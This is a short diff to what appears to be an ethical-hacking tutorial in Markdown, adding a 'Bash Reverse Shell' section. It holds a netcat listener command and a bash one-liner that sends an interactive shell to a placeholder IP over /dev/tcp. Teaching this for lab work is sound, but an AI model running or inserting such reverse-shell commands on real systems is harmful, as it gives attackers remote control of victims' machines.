@@ -3,6 +3,10 @@
   * `nc -nlv -p 449`
 * Take note of the IP address, this is what we will be using to exploit target systems with Reverse shells
 
+## Bash Reverse Shell
+```bash
+/bin/bash -i >& /dev/tcp/ip/4449 0>&1
+```
 ![example](https://github.com/bigbulse/Ethical-Hacking/blob/main/eggs.png)
 
 ## Leveraging Windows
